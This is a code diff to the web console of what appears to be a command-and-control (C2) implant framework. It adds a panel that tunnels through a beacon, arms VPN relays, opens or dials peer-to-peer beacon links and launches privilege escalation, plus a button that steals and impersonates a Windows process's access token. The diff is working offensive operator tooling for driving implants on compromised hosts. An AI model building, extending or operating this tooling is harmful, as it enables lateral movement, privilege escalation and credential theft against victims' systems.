@@ -4160,6 +4160,97 @@ function stEvadePane(agentId) {
       status, out));
 }
 
+// Pivots & privilege, from the host page.
+//
+// The VPN half joins this beacon to the layer-3 tunnel or arms a
+// relay other beacons ride through this one; the peer link dials or
+// listens for a fellow beacon.  Listen and relay open listeners on
+// the host, so they (and the connect, which creates a trust peer)
+// sit behind the confirm box with the wire args shown.  Two honest
+// limits from the implant's own code: "vpn stop" is only reported
+// back -- a relay thread already spawned keeps running until the
+// beacon exits, there is no thread kill -- and a relay endpoint
+// comes from the beacon's --vpn config when the addr field is
+// blank.  Privilege escalation attempts, so it confirms too; the
+// modes are the implant's own two.
+
+function stPivotPane(agentId) {
+  const out = el("pre", { class: "out", style: "display:none;max-height:300px;overflow:auto" });
+  const status = el("span", { class: "sub" },
+    "reach through this beacon: join the tunnel, relay a peer, or dial/listen for a fellow beacon");
+  const addrIn = el("input", { placeholder: "relay endpoint (blank = beacon --vpn)" });
+  const hostIn = el("input", { placeholder: "peer host" });
+  const portIn = el("input", { placeholder: "peer port" });
+  const privSel = el("select", {},
+    ["privileges", "system"].map((m) => el("option", { value: m }, m)));
+  async function ask(kind, args, label) {
+    out.style.display = "block";
+    out.textContent = "asking " + label + "…";
+    try {
+      const r = await stTask(agentId, kind, args || {});
+      out.textContent = label + " · task " + r.tid + "\n" + (r.text || r.err || "(empty)");
+      status.textContent = label + " " + (r.text ? "done" : "failed (" + r.state + ")");
+    } catch (e) { out.textContent = "error: " + e.message; status.textContent = label + " failed"; }
+  }
+  function say(text) {
+    out.style.display = "block";
+    out.textContent = text;
+  }
+  function peerPort() {
+    const n = Number.parseInt(portIn.value.trim(), 10);
+    return Number.isFinite(n) && n >= 1 && n <= 65535 ? n : null;
+  }
+  function relay() {
+    const args = { action: "relay" };
+    const addr = addrIn.value.trim();
+    if (addr) args.addr = addr;
+    confirmBox("vpn relay",
+      "Arm a VPN relay on this host? Other beacons will send their tunnel packets through this one (relay endpoint: " + (addr || "the beacon's --vpn config") + "). It will send:\n\n"
+      + JSON.stringify({ id: agentId, kind: "vpn", args }, null, 2),
+      () => ask("vpn", args, "vpn relay"));
+  }
+  function peer(action) {
+    const port = peerPort();
+    if (!port) { say("peer port must be a whole number between 1 and 65535"); return; }
+    const host = hostIn.value.trim();
+    if (action === "connect" && !host) { say("name the peer host first"); return; }
+    const args = { action, port };
+    if (host) args.host = host;
+    confirmBox("p2p " + action,
+      (action === "listen"
+        ? "Open a peer listener on this host" + (host ? " bound to " + host : " on all interfaces") + " port " + port + "?"
+        : "Dial the peer at " + host + ":" + port + "?")
+      + " Fellow beacons reached this way are trusted with the session. It will send:\n\n"
+      + JSON.stringify({ id: agentId, kind: "p2p", args }, null, 2),
+      () => ask("p2p", args, "p2p " + action));
+  }
+  function escalate() {
+    const mode = privSel.value;
+    confirmBox("escalate privileges · " + mode,
+      "Attempt privilege escalation (mode \"" + mode + "\") on this host? The beacon tries its escalation paths and reports each attempt. It will send:\n\n"
+      + JSON.stringify({ id: agentId, kind: "privesc", args: { mode } }, null, 2),
+      () => ask("privesc", { mode }, "escalate privileges"));
+  }
+  return panel("pivots & privilege",
+    el("div", { class: "body" },
+      el("div", { class: "row", style: "margin-bottom:6px" },
+        el("button", { class: "btn", onclick: () => ask("vpn", {}, "join vpn") }, "join vpn"),
+        el("button", { class: "btn", onclick: () => ask("vpn", { action: "stop" }, "vpn stop") }, "vpn stop"),
+        addrIn,
+        el("button", { class: "btn danger", onclick: relay }, "vpn relay")),
+      el("div", { class: "row", style: "margin-bottom:6px" },
+        hostIn, portIn,
+        el("button", { class: "btn danger", onclick: () => peer("listen") }, "p2p listen"),
+        el("button", { class: "btn danger", onclick: () => peer("connect") }, "p2p connect")),
+      el("div", { class: "row", style: "margin-bottom:6px" },
+        privSel,
+        el("button", { class: "btn danger", onclick: escalate }, "escalate privileges")),
+      el("div", { class: "row", style: "margin-bottom:6px" },
+        el("span", { class: "sub" },
+          "\"vpn stop\" is reported back as asked, but a relay already listening keeps running until the beacon exits — the implant has no thread kill; blank peer host on listen binds all interfaces")),
+      status, out));
+}
+
 // Loot: what the team server's artifact store holds.  Every send rides the
 // catalogue's `artifact` command; name/agent/path ride along even when an
 // rpc does not need them, because the catalogue declares them for the
@@ -4660,11 +4751,18 @@ VIEWS.agent = (view) => {
           onclick: () => act("process.suspend", { pid: Number(p.pid) }, "suspending pid " + p.pid) }, "suspend");
         const resm = el("button", { class: "btn", style: "padding:2px 8px", title: "Windows only",
           onclick: () => act("process.resume", { pid: Number(p.pid) }, "resuming pid " + p.pid) }, "resume");
+        const tokb = el("button", { class: "btn", style: "padding:2px 8px", title: "Windows only: steal this process's token",
+          onclick: () => {
+            confirmBox("process.token · pid " + p.pid + " " + p.cmd,
+              "Steal the access token of this process? The beacon duplicates it and impersonates that user from now on; this is a Windows-only act, and the server writes an audit line. It will send:\n\n"
+              + JSON.stringify({ id: agentId, kind: "process.token", args: { pid: Number(p.pid) } }, null, 2),
+              () => act("process.token", { pid: Number(p.pid) }, "stealing token of pid " + p.pid));
+          } }, "token");
         tb.append(el("tr", {},
           el("td", { class: "mono" }, p.pid), el("td", { class: "mono" }, p.ppid),
           el("td", {}, p.user), el("td", { class: "mono" }, p.started),
           el("td", { class: "mono" }, p.cmd),
-          el("td", {}, el("div", { class: "row", style: "gap:6px" }, kill, susp, resm))));
+          el("td", {}, el("div", { class: "row", style: "gap:6px" }, kill, susp, resm, tokb))));
       }
       const tbl = el("table", {},
         el("thead", {}, el("tr", {}, ["pid", "ppid", "user", "started", "command", ""].map((h) => el("th", {}, h)))),
@@ -5050,7 +5148,8 @@ VIEWS.agent = (view) => {
       stRemotePane(agentId),
       stPersistPane(agentId),
       stAiPane(agentId),
-      stEvadePane(agentId));
+      stEvadePane(agentId),
+      stPivotPane(agentId));
 
     const verbs = el("div", { class: "grid2", style: "margin-top:12px" },
       actionPanel("sleep", cmdForm("sleep", { rpc: "agents.sleep", prefill: { agent: agentId }, after: () => draw(agentId) })),
